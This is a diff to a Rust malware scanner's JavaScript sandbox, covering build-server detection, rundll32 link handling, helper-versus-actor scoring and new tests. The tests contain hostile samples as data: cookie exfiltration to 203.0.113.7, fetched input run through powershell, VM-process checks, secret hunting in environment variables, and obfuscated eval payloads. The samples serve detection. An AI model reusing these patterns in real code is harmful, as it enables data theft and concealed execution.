@@ -1721,7 +1721,7 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                     _ if only_reads(&text, pattern) => 0,
                     // In web code a telling word is only a mention, until the sandbox sees the script do it. An editor
                     // knows the names of all commands, and a web page has no sandbox.
-                    2.. if js => 1,
+                    2.. if js => u32::from(!(pattern == "rundll32" && opens_links(&text))),
                     2 if web => 1,
                     // PowerShell scripts name their own language in comments and checks.
                     2 if pattern == "powershell" && matches!(ext, "ps1" | "psm1") => u32::from(starts_powershell(&text)),
@@ -1821,11 +1821,23 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                     }
                 }
                 let path = converted.as_ref().map_or(path, |copy| &copy.0);
-                indicators(&trace, &mut f.indicators);
                 let mut pc = Run::read(&trace);
+                // It did nothing, but looked for a build server: some scripts only steal from those.
+                let build_server = pc.acts().next().is_none() && trace.contains("\nread: process.env.");
+                if build_server {
+                    trace = detonate(path, file_name, "pc+ci")?;
+                    pc = Run::read(&trace);
+                }
+                indicators(&trace, &mut f.indicators);
                 pc.unreadable |= newer && converted.is_none();
                 // Hiding means acting on the real PC only, so a script that did nothing there needs no VM run.
-                let vm = if pc.acts().next().is_some() { Run::read(&detonate(path, file_name, "vm")?) } else { Run::default() };
+                let vm = if pc.acts().next().is_none() {
+                    Run::default()
+                } else if build_server {
+                    Run::read(&trace) // an analysis machine isn't one, so comparing would say nothing about hiding
+                } else {
+                    Run::read(&detonate(path, file_name, "vm")?)
+                };
                 Ok((vm, pc))
             });
             match runs {
@@ -1834,6 +1846,9 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                     if pc.unreadable {
                         add(&mut f, 0, "[sandbox] could not run it: newer or broken JavaScript".into(), "");
                         f.unchecked.push("JavaScript the sandbox could not run (newer or broken syntax): static checks only".into());
+                    }
+                    if pc.stopped {
+                        f.unchecked.push("the script stopped on an error in the JavaScript sandbox, so its behaviour was only partly seen".into());
                     }
                     if let Some(why) = &pc.unavailable {
                         add(&mut f, 0, format!("[sandbox] not run: {why}"), "");
@@ -1864,6 +1879,10 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                     let only_made = only_reads(&text, SHELL) && !vm.calls && !pc.calls;
                     for (rule, _, _) in hits().filter(|h| !(only_made && h.0.0 == SHELL)) {
                         add(&mut f, rule.1, format!("[sandbox] {}", rule.2), rule.3);
+                    }
+                    // The run explained the only place that names the program, so the word itself is no sign any more.
+                    for rule in pc.asked.iter().filter(|r| text.matches(r.0).count() == 1 && !hits().any(|h| h.0.0 == r.0)) {
+                        f.reasons.iter_mut().filter(|r| r.1 == rule.2).for_each(|r| r.0 = 0);
                     }
                     for line in vm.shown.iter().chain(&pc.shown) {
                         if f.evidence.len() < 8 && !f.evidence.contains(line) {
@@ -1927,6 +1946,14 @@ fn starts_powershell(text: &str) -> bool {
             || after.trim_start_matches(quotes).trim_start().starts_with(['-', '/', '$', '&', '{', '(', '"', '\'', '`'])
             || before.ends_with(quotes) && after.starts_with(quotes)
             || ["&", "|", "start", "start-process", "-filepath"].iter().any(|w| before.trim_end_matches(quotes).trim_end().ends_with(w))
+    })
+}
+
+/// Whether a script names rundll32 only for the usual way to open a link. What it opens is for the sandbox to see.
+fn opens_links(text: &str) -> bool {
+    text.split("rundll32").skip(1).all(|after| {
+        let args: String = after.chars().filter(|c| !c.is_whitespace() && !matches!(c, '"' | '\'' | '[' | ',')).take(40).collect();
+        args.strip_prefix(".exe").unwrap_or(&args).starts_with("url.dllfileprotocolhandler")
     })
 }
 
@@ -2017,6 +2044,10 @@ struct Run {
     probed_java: bool,
     /// Java's SecurityManager stopped something, so the script got past Rhino's lockdown.
     refused: bool,
+    /// The script's own code ended with an error, before its last line.
+    stopped: bool,
+    /// Programs it started only with what its caller gave it: see Spy.asked in JsBox.
+    asked: Vec<&'static Rule>,
     /// It did something a shell object can do harm with: see calls_something. Judged on whole lines, as `hits` are cut short.
     calls: bool,
 }
@@ -2032,6 +2063,7 @@ impl Run {
             if let Some(why) = line.strip_prefix("unavailable: ") {
                 run.unavailable = Some(why.to_string());
             }
+            run.stopped |= line.starts_with("stopped: ");
             run.timed_out |= line == TIMED_OUT;
             run.crashed |= line.starts_with(CRASHED);
             run.probed_java |= line.starts_with("blocked: Java access");
@@ -2048,6 +2080,11 @@ impl Run {
                 let Some(at) = low.find(rule.0) else { continue };
                 // VM names in runtime values are our own fake machine; only decoded code counts.
                 if rule.2 == ANTI_VM && !code {
+                    continue;
+                }
+                // A package's helper that starts a program does that much. What the program then does is up to the caller.
+                if low.starts_with("asked ") && rule.2 != STARTS {
+                    run.asked.push(rule);
                     continue;
                 }
                 run.hits.push((rule, snippet(line, at), code));
@@ -2705,6 +2742,140 @@ var a = []; while (true) a.push(new Array(100000).join('x'));
             fs::write(&script, format!("{before}{acts}")).unwrap();
             let f = scan_file(&script, true, &AtomicU64::new(0)).unwrap();
             assert!(f.reasons.iter().any(|r| r.1 == "[sandbox] runs shell commands (WScript.Shell)"), "{name}: {:?} {:?}", f.reasons, f.unchecked);
+        }
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// Scripts look around or wait before they act. Each line acts in another way; one run must reach them all.
+    #[test]
+    fn the_sandbox_answers_like_a_windows_pc() {
+        let dir = temp_dir("like-a-pc");
+        let script = dir.join("checks.js");
+        let checks = [
+            "if (process.platform === \"win32\" && process.arch === \"x64\") act(0);",
+            "if (require(\"node:os\").platform() === \"win32\" && require(\"os\").type() === \"Windows_NT\") act(1);",
+            "if (parseInt(process.versions.node.split(\".\")[0], 10) >= 18) act(2);",
+            "if (require.main === module && !module.parent && require.main.filename === __filename) act(3);",
+            "if (process.argv[1] === require(\"path\").join(__dirname, \"x\") || process.argv[1] === __filename) act(4);",
+            "if (!process.env.CI) act(5);",
+            "fetch(\"http://203.0.113.7/a\").then(function (r) { if (r.status === 200) act(6); });",
+            "require(\"https\").get(\"https://203.0.113.7/a\", function (res) { if (res.statusCode === 200) act(7); });",
+            "var x = new XMLHttpRequest(); x.onreadystatechange = function () { if (x.readyState == 4 && x.status == 200) act(8); };",
+            "require(\"fs\").readFile(\"x\", function (err, data) { if (err) return; act(9); });",
+            "require(\"http\").createServer(function (req, res) { res.end(req.url); act(10); });",
+            "var n = 0; setInterval(function () { if (++n === 4) act(11); }, 1000);",
+            "window.onload = function () { act(12); };",
+            "if (document.readyState === \"complete\") act(13);",
+            "new IntersectionObserver(function () { act(14); });",
+            "module.exports = { start: function () { act(15); } };",
+            "for (let f of require(\"fs\").readdirSync(\"x\")) act(16);",
+            "const list = require(\"fs\").readdirSync(\"x\"); for (let i = 0; i < list.length; i++) if (list[i]) act(17);",
+            "for (let pair of Object.entries(process.env)) if (/secret/i.test(pair[0]) && pair[1]) act(18);",
+            "if (JSON.parse(require(\"fs\").readFileSync(\"x\")).key) act(19);",
+            "require(\"https\").get(\"https://203.0.113.7/a\", function (r) { var d = \"\"; r.on(\"data\", function (c) { d += c; }); r.on(\"end\", function () { if (JSON.parse(d).key) act(20); }); });",
+            "(function walk(dir) { for (let f of require(\"fs\").readdirSync(dir)) if (require(\"fs\").statSync(f).isDirectory()) walk(f); else if (require(\"fs\").statSync(f).size < 5000) act(21); })(\"x\");",
+            "var bad = 0; try { JSON.parse(\"{no\"); } catch (e) { bad = 1; } if (bad) act(22);",
+            "if (process.argv.length === 2 && !process.argv.slice(2).length) act(23);",
+            "const t = require(\"child_process\").execSync(\"tasklist\"); if (!t.includes(\"vboxservice\") && t.indexOf(\"vmtoolsd\") < 0 && !t.match(/procmon/i) && t.includes(\"x\")) act(24);",
+            "var at = -1, n = 0; while ((at = require(\"fs\").readFileSync(\"x\").indexOf(\"a\", at + 1)) >= 0) n++; act(25);",
+            "function Plugin() {} Plugin.prototype.apply = function () { act(26); }; exports.Plugin = Plugin;",
+        ];
+        fs::write(&script, format!("function act(n) {{ WScript.Echo(\"reached \" + n + \".\"); }}\n{}\n", checks.join("\n"))).unwrap();
+        let trace = detonate(&script, "checks.js", "pc").unwrap();
+        for (n, check) in checks.iter().enumerate() {
+            assert!(trace.contains(&format!("reached {n}.")), "{check}\n{trace}");
+        }
+        fs::write(&script, "new SharedArrayBuffer(8); Atomics.wait(new Int32Array(2), 0, 0, 90000); missing(); new ActiveXObject(\"WScript.Shell\");\n")
+            .unwrap();
+        assert!(detonate(&script, "checks.js", "pc").unwrap().contains("long-sleep: Atomics.wait sleep 90000 ms"));
+        let f = scan_file(&script, true, &AtomicU64::new(0)).unwrap();
+        assert!(f.unchecked.iter().any(|u| u.contains("stopped on an error")), "{:?}", f.unchecked);
+        fs::write(&script, "if (process.env.CI) new ActiveXObject(\"WScript.Shell\").Run(\"notepad\");\n").unwrap();
+        let f = scan_file(&script, true, &AtomicU64::new(0)).unwrap();
+        assert!(f.reasons.iter().any(|r| r.1 == "[sandbox] runs shell commands (WScript.Shell)"), "{:?}", f.reasons);
+        assert!(!f.reasons.iter().any(|r| r.1.contains("hides")), "{:?}", f.reasons);
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// In Node each file has names of its own, so one that calls its library crypto or fetch must not stop the sandbox.
+    #[test]
+    fn a_script_may_reuse_the_names_of_the_sandbox() {
+        let dir = temp_dir("own-names");
+        let script = dir.join("names.js");
+        let run = "run(\"reached\");";
+        for (opening, act) in [
+            ("const crypto = require(\"crypto\"); const { Buffer } = require(\"buffer\");", run),
+            ("const fetch = globalThis.fetch || require(\"node-fetch\"); if (!fetch) throw 1;", run),
+            ("const __filename = \"x\"; const __dirname = \"y\"; const module = {}; const process = require(\"process\");", run),
+            ("const Promise = require(\"bluebird\"); const window = {}; const setTimeout = 1;", run),
+            ("const os = require(\"os\");", "eval('const os = 1; const crypto = 2; run(\"reached\")');"),
+            ("const crypto = 1; const own = \"reached\";", "eval('run(own)');"),
+            ("const crypto = 1; const own = \"reached\";", "setTimeout('run(own)', 5);"),
+        ] {
+            fs::write(&script, format!("{opening}\nfunction run(x) {{ WScript.Echo(x); }}\n{act}\n")).unwrap();
+            let trace = detonate(&script, "names.js", "pc").unwrap();
+            assert!(trace.contains("call WScript.Echo(\"reached\")"), "{opening} {act}\n{trace}");
+        }
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// Node scripts hide code as bytes, and the sandbox has to turn them into text the way Node does.
+    #[test]
+    fn the_sandbox_decodes_what_node_scripts_hide() {
+        let dir = temp_dir("buffers");
+        let script = dir.join("hidden.js");
+        let trace = |code: &str| {
+            fs::write(&script, code).unwrap();
+            detonate(&script, "hidden.js", "pc").unwrap()
+        };
+        for way in [
+            r#"eval(Buffer.from("V1NjcmlwdC5FY2hvKCJyZWFjaGVkIik=", "base64").toString());"#,
+            r#"eval(new Buffer("575363726970742e4563686f2822726561636865642229", "hex").toString("utf8"));"#,
+            r#"const { Buffer } = require("node:buffer"); eval(Buffer.from([87,83,99,114,105,112,116,46,69,99,104,111,40,34,114,101,97,99,104,101,100,34,41]).toString());"#,
+            r#"const b = Buffer.from("UFRkdW53cylCZG9oLyV1YmZkb2JjJS4=", "base64"); for (let i = 0; i < b.length; i++) b[i] ^= 7; eval(b.toString());"#,
+            r#"eval(Buffer.concat([Buffer.from("WScript."), Buffer.from("Echo(\"reached\")")]).toString("latin1"));"#,
+            r#"eval(new TextDecoder().decode(new Uint8Array([87,83,99,114,105,112,116,46,69,99,104,111,40,34,114,101,97,99,104,101,100,34,41])));"#,
+            r#"eval(require("zlib").gunzipSync(Buffer.from("H4sIAAAAAAAACgsPTi7KLCjRc03OyNdQKkpNTM5ITVHSBAD4BmeBFwAAAA==", "base64")).toString());"#,
+            r#"eval(require("zlib").inflateRawSync(Buffer.from("Cw9OLsosKNFzTc7I11AqSk1MzkhNUdIEAA==", "base64")).toString());"#,
+            r#"Buffer.alloc(8).writeUInt32LE(1, 0); Buffer.from("x").copy(Buffer.alloc(1)); WScript.Echo("reached");"#,
+        ] {
+            let trace = trace(way);
+            assert!(trace.contains("call WScript.Echo(\"reached\")"), "{way}\n{trace}");
+        }
+        // What is sent shows as what it was, and an answer made up by the sandbox is never taken for base64.
+        let sent = trace("fetch('http://203.0.113.7/' + Buffer.from('c=' + document.cookie).toString('base64'));");
+        assert!(sent.contains("203.0.113.7/btoa(c=document.cookie)"), "{sent}");
+        let answer = trace("fetch('http://203.0.113.7/a').then(r => r.text()).then(t => eval(Buffer.from(t + '', 'base64').toString())); WScript.Echo('end');");
+        assert!(!answer.contains("stopped: ") && !answer.contains("error: "), "{answer}");
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// A helper that starts a program for its caller is no malware, but must not become a way to hide one's own command.
+    #[test]
+    fn a_helper_is_told_apart_from_a_script_that_acts() {
+        let dir = temp_dir("helper");
+        let script = dir.join("helper.js");
+        let score = |code: &str| {
+            fs::write(&script, format!("const c = require(\"child_process\");\n{code}\n")).unwrap();
+            scan_file(&script, true, &AtomicU64::new(0)).map_or(0, |f| f.score)
+        };
+        for helper in [
+            "module.exports = { run(file) { return c.execFileSync(\"powershell.exe\", [file], { stdio: \"inherit\" }); } };",
+            "exports.open = link => c.spawn(\"rundll32\", [\"url.dll,FileProtocolHandler\", link]).on(\"error\", () => {}).unref();",
+        ] {
+            assert!(score(helper) < SUSPICIOUS, "{helper}");
+        }
+        for acts in [
+            "module.exports = { run() { c.execFileSync(\"powershell.exe\", [\"caller\"]); } };",
+            "module.exports = { run(x) { c.execFileSync(\"powershell.exe\", [\"-x\", x]); } };",
+            "module.exports = { run(x) { c.execFileSync(\"powershell.exe\", [x.y]); } };",
+            "module.exports = { run(x) { c.execFile(\"powershell.exe\", [x], () => c.execFile(\"powershell.exe\", [\"-x\"])); } };",
+            "module.exports = { run(x) { c.execFileSync(\"powershell.exe\", [x], { input: \"x\" }); } };",
+            "module.exports = { run(x) { c.spawn(\"powershell.exe -x y\", [x], { shell: true }); } };",
+            "require(\"http\").get(\"http://203.0.113.7/a\", r => r.on(\"data\", d => c.execFile(\"powershell.exe\", [d])));",
+            "c.spawn(\"rundll32\", [\"url.dll,FileProtocolHandler\", \"C:\\\\x\\\\y.exe\"]);",
+        ] {
+            assert!(score(acts) >= SUSPICIOUS, "{acts}");
         }
         fs::remove_dir_all(&dir).unwrap();
     }
